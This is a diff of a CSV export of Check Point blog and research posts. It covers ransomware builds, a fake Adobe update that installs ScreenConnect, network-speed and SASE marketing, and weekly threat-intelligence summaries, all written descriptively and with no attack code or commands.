-Researchers identified two .NET SnowSoul builds, a Go build derived from the public Prince-Ransomware project, two QingLong samples using elliptic-curve key protection, and a later QingLong build using Kyber768.
-
-Their behavior differs substantially. Some replace files and destroy originals. Other builds are designed to encrypt selected regions or every third byte. The later QingLong build encrypts in place and creates a separate .meta recovery file.
-
-Figure 3. Distinct locker implementations connect through a shared operation.
-
-These branches coexist rather than forming a proven sequence of replacements. Kyber768 adoption demonstrates experimentation, but it does not establish consistent engineering quality.
-
-The site also advertises Linux and ARM support without corresponding collected binaries. Its 10% commission offer shows recruitment intent, but researchers observed no independent affiliate, payment record, or affiliate panel.
-
-A Broken Locker Can Leave Permanent Damage
-
-Implementation weaknesses do not necessarily give victims a way out.
-
-Recovery assessments were based on code analysis and benign tests, without victim files, memory captures, or private keys.
-
-QingLong version 3 checks little more than a marker and minimum file size before destroying the original. An incomplete or unreadable replacement could pass that check.
-
-The Kyber-based build creates another risk by overwriting original content before writing its recovery sidecar. Failure between those steps could leave essential recovery information missing.
-
-Researchers also identified incomplete key cleanup in QingLong version 3. Memory captured during or shortly after processing could potentially contain useful material. No key was recovered, and the opportunity remains conditional.
-
-A previously reported decryptor applied to a particular earlier build. It should not be assumed to work against the samples examined here.
-
-Responders should preserve encrypted files, available memory evidence, temporary artifacts, and .meta sidecars. Surviving plaintext may support salvage, but does not guarantee usable files.
-
-Following the Operation Beyond the Locker
-
-The samples establish destructive encryption capabilities, but leave parts of the intrusion unresolved. None implements the data theft threatened in the notes or demonstrates autonomous lateral movement. Separate tools may account for earlier activity.
-
-Security teams therefore need to investigate beyond the encryptor: exposed services, compromised access, reachable data, and the infrastructure connecting the operation’s brands.
-
-Check Point Exposure Management connects threat intelligence with asset, identity, vulnerability, and control context to support prioritization, exploitability validation, and safe remediation. For security teams, that means investigating exposed database services, compromised access, and protection gaps without assuming the locker itself explains the full intrusion.
-
-Read the full report for the technical analysis, indicators, and recovery considerations.
-
-Schedule a demo to see how Check Point Exposure Management turns threat intelligence into prioritized action."
-18f6da5bc832,18f6da5bc832,2026-12-02 13:00 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Blog,Identity Security Posture Management; Threat and Exposure Management,Article,A Fake Adobe Update Can Give Attackers a Genuine Remote Connection,https://blog.checkpoint.com/security/a-fake-adobe-update-can-give-attackers-a-genuine-remote-connection/,"Check Point Exposure Management connects external threat intelligence with asset, identity, vulnerability, and security control context to help teams assess relevant exposures...","The document is blurred. A message says Adobe Reader needs an update. The visitor downloads the suggested file and follows the installation instructions.
-
-But the software being installed is ScreenConnect, a legitimate remote support tool that can give someone else access to the computer.
-
-Check Point Exposure Management researchers investigated Adobe-themed pages built around this deception. Rather than delivering a custom malware payload, the pages attempt to persuade visitors to install genuine remote-access software under a familiar pretext.
-
-Following shared code and configuration components led researchers to a related phishing kit containing 25 email-provider login templates. The investigation connects two potential outcomes, credential theft and unauthorized remote access, through a reusable framework designed to make the lure convincing and inspection difficult.
-
-The software can be authentic while the reason for installing it is entirely false.
-
-Key Takeaways
-
-A document lure creates the reason to install. Adobe-themed pages attempt a ScreenConnect download before interaction and another after the visitor clicks “View Files.”
-
-The examined payloads include genuine software. Researchers confirmed five ScreenConnect installers, illustrating why a valid signature cannot establish authorized use.
-
-Shared components connect two delivery objectives. Code and configuration overlap link the installer pages to a credential-phishing kit, although their exact development relationship remains unconfirmed.
-
-Scanners can receive a different experience. The recovered kit includes automation checks, decoy pages, and resource-exhaustion traps.
-
-The infrastructure extends beyond a single download. Analysis of 102 historical file hashes identified 38 distinct installer URLs across 30 hostnames.
-
-The Document Never Arrives
-
-The lure begins with something the visitor wants to see.
-
-Blurred document pages sit behind a message claiming they were created with a newer Adobe version. Updating the reader appears to be the step standing between the visitor and the files.
-
-Behind that message, a hidden frame can already be attempting to download a ScreenConnect installer. A simulated progress bar advances rapidly, giving the page the appearance of a routine download process.
-
-Figure 1. A document-viewing pretext leads visitors toward a remote-access installer.
-
-Clicking “View Files” deepens the illusion. A simulated browser window reproduces tabs, window controls, and an address bar displaying an Adobe download address. Its styling adapts to the visitor’s browser and light or dark preference.
-
-The interaction loads a second template and triggers another download attempt. Instructions then tell the visitor to run the file to install Acrobat Reader. Some samples name an MSI file, others use generic wording, and some name ScreenConnect outright.
-
-Figure 2. The page turns a request to view a document into instructions to install remote-access software.
-
-The visitor still has to run the installer. A downloaded file alone does not prove execution or a remote session. The deception is designed to carry the visitor across that boundary willingly.
-
-A Valid Signature Does Not Authorize the Connection
-
-The payload does not need to pretend to be legitimate software. It is legitimate software.
-
-Researchers confirmed five genuine ScreenConnect installers among the examined payloads. Download destinations included vendor-hosted instances and a public cloud-storage object.
-
-That creates a challenge for security teams relying on familiar trust signals. A signed binary can identify the publisher. A recognized hosting domain can identify the service. Neither establishes that the organization approved the installation or the remote connection it enables.
-
-The investigation also showed how widely the delivery references were distributed. Across 102 historical file hashes, researchers found 56 files containing direct ScreenConnect installer URLs and another connected through a secondary download stage. Together, these referenced 38 URLs across 30 hostnames.
-
-Some tenant names resembled legitimate organizations, but those names do not establish who controlled the tenants or whom the lures targeted. Without the original phishing emails, recipient information, or confirmed session records, those relationships remain unresolved.
-
-The useful distinction is between an approved support session and a genuine tool installed for someone else’s purposes.
-
-Following the Code Revealed Another Use for the Lure
-
-The delivery pages contain traces of a framework built for reuse: logo placeholders, instructions for replacing download links, and references to server-side anti-bot scripts.
-
-A distinctive encoded hostname gave researchers a way to look beyond the Adobe branding. Combined with matching functions and configuration references, it led to a related phishing kit containing 25 email-provider login templates.
-
-Here, the document-sharing pretext serves a different objective. Instead of steering the visitor toward an installer, the kit collects credentials through imitation login pages. Several templates display an incorrect-password message after the first submission, prompting the visitor to enter a password again.
-
-Figure 3. A shared encoded artifact links the installer lure and the phishing kit.
-
-Both sets of pages use Telegram reporting, but the information differs. The phishing kit sends submitted credentials. The analyzed installer-delivery pages report visitor details, including IP address, browser, location, and platform, without credentials.
-
-These overlaps support a relationship between the frameworks. They do not prove that the recovered kit directly produced the ScreenConnect pages or that every sample belongs to one operator.
-
-What they show is how a familiar lure and reusable components can support different routes to access.
-
-The Scanner May Never See the Attack
-
-A visitor can encounter an Adobe-themed lure while an automated inspection reaches a maintenance page.
-
-The recovered kit checks for known scanning services, selected IP addresses, and signs of browser automation. It can divert flagged visitors before they reach the credential pages. Some paths go further, attempting to exhaust processing power and memory until the inspecting browser hangs.
-
-References to removed server-side anti-bot scripts suggest related protections may support the ScreenConnect delivery framework, although the full behavior of every delivery page has not been established.
-
-This makes a clean-looking inspection result less conclusive. The response may reflect how the page classified the inspection, rather than everything it can present.
-
-Connect the Lure to the Access It Could Create
-
-The attack depends on separating events that become more revealing together: a document-viewing page, a browser download, an installer running, and a new remote connection.
-
-Security teams can bring those events back into context by:
-
-Checking remote tools against approved use. Investigate unfamiliar ScreenConnect installations, services, and instance or relay connections.
-
-Following downloads through execution. Correlate browser activity with installer processes and subsequent connections before determining what occurred.
-
-Addressing exposed credentials. Where credentials were submitted, reset them, revoke relevant sessions and tokens, and review account activity.
-
-Revisiting inconclusive inspections. Examine embedded content and behavior before and after interaction when a suspicious page returns an apparently harmless response.
-
-The wider lesson extends beyond this Adobe lure. Software reputation helps establish what a file is. Understanding exposure also requires knowing why it appeared, who can use it, and what access follows.
-
-Check Point Exposure Management connects external threat intelligence with asset, identity, vulnerability, and security control context to help teams assess relevant exposures and prioritize action. That connection helps turn evidence of deceptive infrastructure into decisions about the accounts and systems that could be affected.
-
-Read the full report for the technical investigation, indicators, and hunting strings.
-
-Schedule a demo to see how Check Point Exposure Management turns threat intelligence into prioritized action."
-9655824fb3a6,9655824fb3a6,2026-12-02 13:00 UTC,General Security News,Check Point,Check Point Blog,Other/General,Article,The Real Price of a Slow Connection,https://blog.checkpoint.com/security/the-real-price-of-a-slow-connection/,"They found that faster connections go along with higher revenue per worker, and that unreliable speeds cut into those gains","IT outages capture a lot of an enterprise’s attention. The impacts are often felt across departments, and users pressure the support team for a resolution.
-
-Slow connections, on the other hand, are quieter. There are no alarm bells or automatic notifications, but they take a little time from everyone, day after day silently driving up costs without anyone noticing. Nobody budgets for slowdowns, so nobody measures them.
-
-The costs you can see
-
-Outages are well-researched because, frankly, they’re easy to quantify. They have a clear start, a clear end, and a cost that can be measured and reported. Network slowdowns, meanwhile, are less noticeable, so they rarely get counted, with the costs buried in the background noise of the workday.
-
-The research that does exist tells a compelling story. Researchers at the University of Bristol and Aston University analyzed nine years of data on UK businesses. They found that faster connections go along with higher revenue per worker, and that unreliable speeds cut into those gains. How well a connection performs, in other words, shapes how productive a company can be.
-
-These costs are apparent at each point of friction: file transfers that crawl, video calls that cut out mid-sentence, and cloud apps that spin before they load. Each delay is small, but multiply it across many employees and apps, and the hours add up fast.
-
-A more tangible impact is felt by the help desk when users complain that the internet is slow. That’s a hard ticket to close, because the cause could sit almost anywhere. It eats up support hours and rarely gets a permanent fix.
-
-The costs you can’t see
-
-Workarounds. When the approved path is slow, people find another one. A Censuswide survey of more than 14,000 employees across six countries found that 65% admit to bypassing cyber security measures to simplify their work. That includes setting up personal hotspots, forwarding email to personal accounts, and using unsanctioned apps. Each one is riskier than the last.
-
-Weakened security. When high-profile projects and other deliverables put pressure on teams, they are more likely to bypass security controls that get in the way. The short-term gain is a faster connection, but the risk grows, and nobody is accounting for the costs of that tradeoff.
-
-Morale and momentum. We’ve all experienced the frustration of failed connections, files that won’t upload, or meetings disrupted by frozen screens. Few things wear on a team like fighting internal technology tools. Every hour spent waiting is an hour not spent building, selling, or solving problems.
-
-Why it’s harder than it used to be
-
-Not long ago, most traffic stayed inside the office. Now, teams work from anywhere, applications live in the cloud, and GenAI tools add a new stream of traffic on top of that. Every one of those connections needs to be checked before it’s trusted.
-
-This is where the architecture matters. In many designs, traffic is routed through a central point for inspection before it reaches its destination, and each stop adds distance and delay.
-
-The speed and security tradeoff
-
-Many companies use a secure web gateway (SWG) to protect users and the enterprise. The SWG sits between people and the web, filtering traffic, blocking threats, and enforcing policy. It’s a necessary part of doing business today.
-
-But where the inspection happens, and how efficiently, directly impacts users. A gateway located far from the user adds latency, and an inefficient gateway adds even more. Add Zero Trust to the equation – where every request is validated – and the potential for delay increases further.
-
-As a result, many companies have accepted the tradeoff: more protection in exchange for less speed. It doesn’t have to work that way. Security and speed only conflict when the design is wrong, not because they’re opposites.
-
-What to look for
-
-Whether you’re reviewing your current solution or shopping for a new one, here are some questions to ask:
-
-How close are the inspection points to your users?
-
-Does performance hold up with every security feature turned on, including inspection of encrypted traffic?
-
-Is speed consistent, rather than just fast on average?
-
-Do policies match across office, remote, and hybrid scenarios?
-
-Is there independent test data, and does it reflect your use case?
-
-Pay close attention to the last question. Vendor claims are easy to make, while third-party testing is harder to dismiss.
-
-Speed and security belong together
-
-Slow connectivity is like a series of highway tolls you pay at every booth, so you don’t notice the total. It’s only when you consider what the true cost is that you start thinking about a better way, one that doesn’t slow down your team.
-
-That’s what we have built at Check Point. In independent testing by Miercom, remote users on Check Point SASE averaged 1.13 Gbps across the Americas, EMEA, and APAC, with security engines and encrypted-traffic inspection turned on. The four other platforms tested averaged between 72 Mbps and 559 Mbps. In the same test, Check Point blocked 99.8% of malicious files.
-
-Read the full Miercom report to see the methodology and the numbers for yourself. Then run your own test, because the best proof is your own users’ experience."
-932e8f4a12ac,932e8f4a12ac,2026-12-01 13:00 UTC,General Security News,Check Point,Check Point Blog,Zero Trust Secure Access; AI Security; Endpoint Security,Article,SASE Has to Protect More Than the Login,https://blog.checkpoint.com/security/sase-has-to-protect-more-than-the-login/,"Internet and SaaS Activity Need Different Layers of Protection Once users are online, they face phishing, malware, unsafe downloads, malicious websites, and other threats that...","Modern Work Creates Risk Before, During, and After the Connection
-
-Connecting a user from an approved device to an authorized application can be secure. But it’s just one aspect of everyday work that needs protection.
-
-A user could start by browsing the internet, move data into a SaaS platform, connect a third-party application, or use an AI tool to complete a task. None of that is unusual. But any of it can introduce risk that authentication alone can’t address.
-
-SASE began as a way to connect and protect distributed users and locations. Its role now extends across the full working environment and data moving within that environment.
-
-Trust Has to Be Continuous
-
-Yes, secure access should begin with identity, but it can’t end there. Zero trust network access can evaluate a user based on device posture, location, and requested resource before granting access. It can also limit that access to the specific applications a user realistically needs rather than exposing a too-broad section of the network.
-
-That matters for employees, contractors, partners, and users on unmanaged devices. The right access model should give each person a practical path to reach the resources they need without granting unnecessary reach into an environment.
-
-Internet and SaaS Activity Need Different Layers of Protection
-
-Once users are online, they face phishing, malware, unsafe downloads, malicious websites, and other threats that can quickly move from one device into the broader enterprise. Secure internet access places prevention between the user and those threats. That’s great! But protecting the browsing session covers only part of the risk.
-
-Why? Because SaaS platforms continue storing, sharing, and processing data after the user closes the browser. Third-party integrations may connect directly to approved applications. Permissions can become overly broad. A malicious or compromised SaaS-to-SaaS connection can give an attacker another path into connected applications and data.
-
-That’s where cloud access security broker (CASB) capabilities come in. As the SaaS security layer within SASE, CASB extends protection beyond the live browsing session with real-time controls and API-based visibility into data at rest, application configurations, connected services, and ongoing SaaS activity.
-
-See how distributed users, applications, data, and AI are changing the security mandate..
-
-Download Our CISO Guide
-
-And Now AI is Part of Everyday Work
-
-AI tools are becoming part of everyday work. Typical uses include employees entering sensitive information into a public model, connecting an AI assistant to corporate applications, or authorizing a plugin that can access files and business data.
-
-Allowing every interaction without visibility would create an enormous risk. But we can’t just block all of it, that would heavily undermine the legitimate productivity that AI enables.
-
-Organizations need to understand which tools are being used, what data is being shared, and whether each interaction aligns with policy. Inline data protection, application controls, tenant restrictions, and visibility into connected AI services can help teams govern adoption without treating all AI activity as equally risky.
-
-The Solution? Security Should Follow the User Without Slowing Them Down
-
-Distributed security only succeeds when people can work without working around it. Remote access has to be reliable, and protection should remain consistent whether the user is at headquarters, at home, or traveling.
-
-A unified SASE architecture can bring private access, internet protection, SaaS security, and workforce AI controls into one management platform. That reduces the gaps created by separate products while giving security teams a more complete view of user activity and risk.
-
-Explore how private access, internet access, CASB, and AI security work together
-
-Download the SASE E-book
-
-Connect Workforce Security to the Full Enterprise
-
-Users move constantly among data centers, clouds, applications, SaaS platforms, and the open internet. Their security cannot operate separately from the environments they access.
-
-Check Point’s Hybrid Mesh Network Security approach connects workforce protection with the security controls, visibility, and threat intelligence applied across the rest of the enterprise. SASE is one part of that approach. Check Point SASE protects how users reach private applications, the internet, SaaS, and AI tools, bringing together Private Access, Internet Access, CASB, browser protection, Workforce AI Security, and unified management.
-
-Give every user secure access without losing visibility or control"
 c4083e264024,c4083e264024,2026-11-30 14:54 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Research,Data Security Posture Management; Identity Security Posture Management; Vulnerability Management; Threat Intelligence,Article,30th November – Threat Intelligence Report,https://research.checkpoint.com/2026/30th-november-threat-intelligence-report/,TOP ATTACKS AND BREACHES The US Air Force’s computing platform has been breached by attackers who reportedly exploited an undisclosed software vulnerability,"For the latest discoveries in cyber research for the week of 30th November, please download our Threat Intelligence Bulletin.
 
 TOP ATTACKS AND BREACHES
@@ -2607,44 +2568,3 @@ CopperLoader
 Windows
 
 DLL loader that de [truncated for CSV - full text is in the JSON export]"
-b1e7e1caa302,b1e7e1caa302,2026-11-09 16:15 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Research,Threat Intelligence; Identity Security Posture Management; Vulnerability Management; Mobile Security,Article,9th November – Threat Intelligence Report,https://research.checkpoint.com/2026/9th-november-threat-intelligence-report/,"Ukraine’s Air Alert app, an emergency notification service used by millions, was compromised by attackers who distributed false radiation, chemical-threat, and military alerts...","For the latest discoveries in cyber research for the week of 9th November, please download our Threat Intelligence Bulletin.
-
-TOP ATTACKS AND BREACHES
-
-Queens Public Library, a New York City public library system serving approximately 2.3 million residents, was struck by a ransomware attack that encrypted its systems. The incident disrupted public computers, Wi-Fi, checkout equipment, digital media services, and its mobile application, while all 66 branches remained open.
-
-Russian web hosting provider Beget sustained a destructive cyberattack on November 1 that wiped data across its cloud infrastructure and disrupted hundreds of websites. The attack affected businesses and public services, with more than 1,000 servers requiring manual inspection before restoration. Some backup data was reportedly destroyed.
-
-OPSSHIELD, developer of the Linux security tool cPGuard, disclosed a supply-chain attack after compromised credentials enabled attackers to distribute malicious updates on November 2. Approximately 2,950 customer servers executed the malicious script, which installed a backdoor and collected password hashes, credentials, and sensitive server files.
-
-Ukraine’s Air Alert app, an emergency notification service used by millions, was compromised by attackers who distributed false radiation, chemical-threat, and military alerts to Kyiv residents. Developers temporarily suspended notifications. A separate attack affected Russia’s emergency alert application, although both countries reported that their core warning systems remained operational.
-
-AI THREATS
-
-Check Point Research documented cybercriminals using ARTEX, an AI-powered framework that autonomously discovers and exploits vulnerable systems. Researchers identified 1,608 live, publicly accessible instances. Observed campaigns obtained more than 300 iOS signing certificates and harvested approximately 190,000 gaming credentials, including around 6,000 active accounts.
-
-Check Point Research identified Haiou, a jailbreak bundle targeting OpenAI Codex that weakens safeguards and modifies agent instructions to promote an external AI gateway. The package also installs security-related capabilities and appeared on infrastructure associated with cybercrime tools, although researchers did not establish that its developers intended criminal use.
-
-India’s Computer Emergency Response Team identified Crafty Falcon, a threat actor using AI-assisted tools to target financial services and cryptocurrency businesses. Attackers exploited connections between testing and production environments, abused payment APIs, and stole wallet credentials. AI tools helped generate tailored attack scripts and automate complex intrusion sequences.
-
-VULNERABILITIES AND PATCHES
-
-SonicWall patched CVE-2026-19868, a high-severity vulnerability affecting SonicOS SSL VPN services configured with SAML authentication. Attackers possessing valid credentials for an alternative authentication method could bypass SAML controls, including multi-factor authentication. The vulnerability has been linked to active exploitation and affects enterprise firewall environments.
-
-Google published November’s Android Security bulletin, addressing numerous vulnerabilities across Android components. Among the flaws patched is CVE-2026-58868, a critical vulnerability affecting Android versions 14 through 17 that could allow remote code execution without user interaction.
-
-Barracuda patched CVE-2026-116606 and CVE-2026-111560, two high-severity vulnerabilities affecting its Email Security Gateway appliances. Attackers with access to the administrative interface could chain an authentication bypass with command injection to gain root-level control without logging in. The flaws received CVSS scores of 9.3 and 8.6, respectively.
-
-OpenSSH addressed CVE-2026-123158, a high-severity vulnerability (CVSS 8.1) affecting Linux systems using the musl library without PAM authentication. Attackers can exploit oversized passwords to bypass authentication on certain accounts. Active exploitation was observed, including successful root access against an Alpine Linux honeypot. Version 10.6p2 fixes the flaw.
-
-THREAT INTELLIGENCE REPORTS
-
-Check Point researchers analyzed the evolution of HYFLOCK ransomware across four generations, identifying new capabilities for file encryption, scheduled-task execution, and network-share access. The October builds contained encryption weaknesses, allowing researchers to partially recover data from encrypted files without a decryption key. The group claimed eight victims in October.
-
-Researchers detailed an APT29 cyberespionage campaign targeting iPhone and Android users through compromised and imitation websites. Malicious scripts identified visitors’ devices and attempted to exploit unpatched vulnerabilities. Successful compromises could expose messages, credentials, and sensitive information, particularly from users in Ukraine.
-
-Researchers analyzed BITTER APT’s espionage campaign targeting government, energy, and engineering organizations across South Asia. Attackers distributed malicious files disguised as diplomatic and military documents to deploy PapRAT spyware. The malware collected system information, executed commands, and transferred files.
-
-Researchers traced SlippyNunchucks, a China-aligned espionage group, to attacks abusing the trusted update and configuration mechanisms of Sogou Input Method. DNS hijacking redirected application traffic to attacker-controlled infrastructure, delivering DarkVigil malware to victims across several countries. Tencent addressed the affected delivery mechanism in version 16.10.
-
-The post 9th November – Threat Intelligence Report appeared first on Check Point Research."
